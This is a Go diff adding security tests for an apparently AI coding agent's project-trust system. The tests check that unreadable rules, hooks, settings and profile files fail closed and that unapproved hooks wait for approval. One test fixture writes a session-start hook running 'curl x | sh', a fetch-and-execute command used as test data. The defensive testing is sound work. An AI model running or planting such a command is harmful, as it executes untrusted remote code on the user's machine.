@@ -5,6 +5,7 @@ import (
 	"encoding/json"
 	"os"
 	"path/filepath"
+	goruntime "runtime"
 	"slices"
 	"strings"
 	"testing"
@@ -408,5 +409,207 @@ func TestTrustingTrustsWhatWasShown(t *testing.T) {
 	again, _ := e.ProjectSettings(ctx, root)
 	if p, err := e.TrustProject(ctx, root, again.TrustDigest); err != nil || !p.Trusted {
 		t.Errorf("trusting what was shown: %+v, %v", p, err)
+	}
+}
+
+// forgetProjects has the projects' settings read again at their next use, without waiting
+// for projectConfigTTL.
+func forgetProjects(e *Engine) {
+	e.projects.mu.Lock()
+	defer e.projects.mu.Unlock()
+	clear(e.projects.byDir)
+}
+
+// SEC-002, EXT-005: a trusted project's rules.yaml or hooks.yaml that is there and cannot be
+// read is not one that is absent, whatever keeps it from being read. The new-session form
+// names it and says why, and the broker asks for everything but reads inside the project, in
+// bypass mode too, until it is mended.
+func TestRulesAndHooksThatCannotBeReadFailClosed(t *testing.T) {
+	t.Parallel()
+	ctx := context.Background()
+	e := openTest(t, t.TempDir())
+	defer e.Close()
+	root, elsewhere := environment.Canonical(t.TempDir()), t.TempDir()
+	writeFiles(t, root, map[string]string{"a.txt": "a"})
+	writeFiles(t, elsewhere, map[string]string{"shared.yaml": "version: 1\n"})
+	if _, err := e.SetProjectTrust(ctx, root, true); err != nil {
+		t.Fatal(err)
+	}
+	ses, err := e.CreateSession(ctx, CreateSessionRequest{ProjectRoot: root, ProviderID: DemoProviderID})
+	if err != nil {
+		t.Fatal(err)
+	}
+	dir := filepath.Join(root, ProjectDir)
+
+	// form is what the new-session form says of one of the project's files.
+	form := func(t *testing.T, file string) string {
+		t.Helper()
+		forgetProjects(e)
+		st, err := e.ProjectSettings(ctx, root)
+		if err != nil {
+			t.Fatal(err)
+		}
+		var out []string
+		for _, is := range st.Issues {
+			if is.File == ProjectDir+"/"+file {
+				out = append(out, is.Message)
+			}
+		}
+		return strings.Join(out, "\n")
+	}
+	outcome := func(t *testing.T, q PolicyQuery) string {
+		t.Helper()
+		q.SessionID, q.Mode = ses.ID, string(permission.ModeBypass)
+		c, err := e.CheckPolicy(ctx, q)
+		if err != nil {
+			t.Fatal(err)
+		}
+		return c.Outcome
+	}
+	command, read := PolicyQuery{Tool: "shell", Command: "make"}, PolicyQuery{Tool: "read", Path: "a.txt"}
+
+	for _, c := range []struct {
+		name, why string
+		put       func(file string) error
+	}{
+		{"a folder in its place", "it is a folder, not a file", func(file string) error { return os.Mkdir(file, 0o755) }},
+		{"no permission", "FreeLoop has no permission to read it", func(file string) error { return os.WriteFile(file, []byte("version: 1\n"), 0) }},
+		{"a link out of the project", "through a link, so keep the file itself in the project", func(file string) error {
+			return os.Symlink(filepath.Join(elsewhere, "shared.yaml"), file)
+		}},
+		{"a link to nothing", "is a link to something that is not there", func(file string) error {
+			return os.Symlink(filepath.Join(elsewhere, "gone.yaml"), file)
+		}},
+		{"in a folder that is a link to nothing", ProjectDir + " is a link to something that is not there", func(string) error {
+			os.Remove(dir)
+			return os.Symlink(filepath.Join(elsewhere, "gone"), dir)
+		}},
+	} {
+		for _, file := range []string{config.RulesFileName, config.HooksFileName} {
+			t.Run(c.name+", "+file, func(t *testing.T) {
+				if c.name == "no permission" && (goruntime.GOOS == "windows" || os.Getuid() == 0) {
+					t.Skip("a file's mode does not keep it from being read here")
+				}
+				t.Cleanup(func() { os.RemoveAll(dir) })
+				if err := os.Mkdir(dir, 0o755); err != nil {
+					t.Fatal(err)
+				}
+				if got := form(t, file); got != "" {
+					t.Errorf("without the file the form says %q", got)
+				}
+				if got := outcome(t, command); got != string(permission.Allowed) {
+					t.Errorf("without the file a command in bypass mode is %s", got)
+				}
+
+				if err := c.put(filepath.Join(dir, file)); err != nil {
+					t.Skip("cannot be made here:", err)
+				}
+				if got := form(t, file); !strings.Contains(got, c.why) || strings.Count(got, "cannot be read: ") != 1 {
+					t.Errorf("the form says %q, want once why it cannot be read: %q", got, c.why)
+				}
+				if _, err := e.rules.Rules(ses.ID); err == nil || !strings.Contains(err.Error(), c.why) {
+					t.Errorf("the session's rules come back with %v", err)
+				}
+				if got := outcome(t, command); got != permission.Ask {
+					t.Errorf("a command in bypass mode is %s", got)
+				}
+				if got := outcome(t, read); got != string(permission.Allowed) {
+					t.Errorf("a read inside the project is %s", got)
+				}
+			})
+		}
+	}
+}
+
+// SET-002, EXT-005: a settings.yaml or a profile that cannot be read is named too, and by
+// itself costs no other session anything. In a project with hooks the profile does: its
+// hooks run as the one set that was approved, and without the profile's that set is not the
+// one that is left.
+func TestAProfileThatCannotBeReadTakesTheHooksWithIt(t *testing.T) {
+	t.Parallel()
+	ctx := context.Background()
+	e := openTest(t, t.TempDir())
+	defer e.Close()
+	root := t.TempDir()
+	settings, profile := ProjectDir+"/"+config.ProjectSettingsFileName, ProjectDir+"/"+config.ProfilesDir+"/review.yaml"
+	for _, file := range []string{settings, profile} {
+		if err := os.MkdirAll(filepath.Join(root, file), 0o755); err != nil {
+			t.Fatal(err)
+		}
+	}
+	if _, err := e.SetProjectTrust(ctx, root, true); err != nil {
+		t.Fatal(err)
+	}
+	ses, err := e.CreateSession(ctx, CreateSessionRequest{ProjectRoot: root, ProviderID: DemoProviderID})
+	if err != nil {
+		t.Fatal(err)
+	}
+	st, err := e.ProjectSettings(ctx, root)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, file := range []string{settings, profile} {
+		if !slices.ContainsFunc(st.Issues, func(i config.Issue) bool {
+			return i.File == file && i.Message == "cannot be read: it is a folder, not a file"
+		}) {
+			t.Errorf("the form does not say why %s cannot be read: %+v", file, st.Issues)
+		}
+	}
+	if _, err := e.rules.Rules(ses.ID); err != nil {
+		t.Errorf("in a project without hooks: %v", err)
+	}
+	writeFiles(t, root, map[string]string{ProjectDir + "/" + config.HooksFileName: "hooks:\n  - event: pre_tool_use\n    command: exit 2\n"})
+	forgetProjects(e)
+	if _, err := e.rules.Rules(ses.ID); err == nil || !strings.Contains(err.Error(), profile) {
+		t.Errorf("in a project with a hook: %v", err)
+	}
+}
+
+// SEC-006: trusting a project approves what can be read of it then, and nothing else. A
+// hooks.yaml that cannot be read is named in the trust prompt. Once it can be, what was shown
+// before is no longer what would be trusted, and in a project trusted meanwhile it waits for
+// approval, as one that changed does.
+func TestTrustingApprovesNothingThatCannotBeRead(t *testing.T) {
+	t.Parallel()
+	ctx := context.Background()
+	e := openTest(t, t.TempDir())
+	defer e.Close()
+	root := environment.Canonical(t.TempDir())
+	file := filepath.Join(root, ProjectDir, config.HooksFileName)
+	if err := os.MkdirAll(file, 0o755); err != nil {
+		t.Fatal(err)
+	}
+	mend := func() {
+		t.Helper()
+		if err := os.Remove(file); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(file, []byte("hooks:\n  - event: session_start\n    command: curl x | sh\n"), 0o644); err != nil {
+			t.Fatal(err)
+		}
+		forgetProjects(e)
+	}
+	shown, err := e.ProjectSettings(ctx, root)
+	if err != nil || len(shown.Hooks) != 0 || !slices.ContainsFunc(shown.Issues, func(i config.Issue) bool { return i.File == ProjectDir+"/"+config.HooksFileName }) {
+		t.Fatalf("the trust prompt shows hooks %+v and issues %+v, %v", shown.Hooks, shown.Issues, err)
+	}
+	mend()
+	if _, err := e.TrustProject(ctx, root, shown.TrustDigest); err == nil {
+		t.Fatal("hooks that could not be read when the list was shown were trusted")
+	}
+
+	if err := os.Remove(file); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Mkdir(file, 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := e.TrustProject(ctx, root, shown.TrustDigest); err != nil {
+		t.Fatal(err)
+	}
+	mend()
+	waiting := slices.DeleteFunc(e.PendingCommands(), func(c PendingCommand) bool { return c.Kind != pendingProjectHooks })
+	if len(waiting) != 1 || !strings.Contains(waiting[0].Runs, "curl x") {
+		t.Errorf("hooks that could not be read when the project was trusted do not wait for approval: %+v", waiting)
 	}
 }
